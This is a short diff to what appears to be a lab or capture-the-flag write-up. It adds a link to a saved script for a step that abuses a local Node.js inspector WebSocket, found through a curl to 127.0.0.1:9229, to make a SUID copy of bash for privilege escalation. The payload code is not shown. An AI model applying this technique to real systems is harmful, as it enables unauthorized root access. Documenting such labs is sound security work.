@@ -302,7 +302,7 @@ curl -s http://127.0.0.1:9229/json
 }]
 ```
 
-I then used a Python script to connect to the WebSocket and execute JavaScript that creates a SUID copy of bash:
+I then used a Python script to connect to the WebSocket and execute JavaScript that creates a SUID copy of bash. The recorded code is stored as [reactor-node-inspector-rce.py](../../../scripts/host-privilege/reactor-node-inspector-rce.py):
 
 ```bash
 python3 -c "
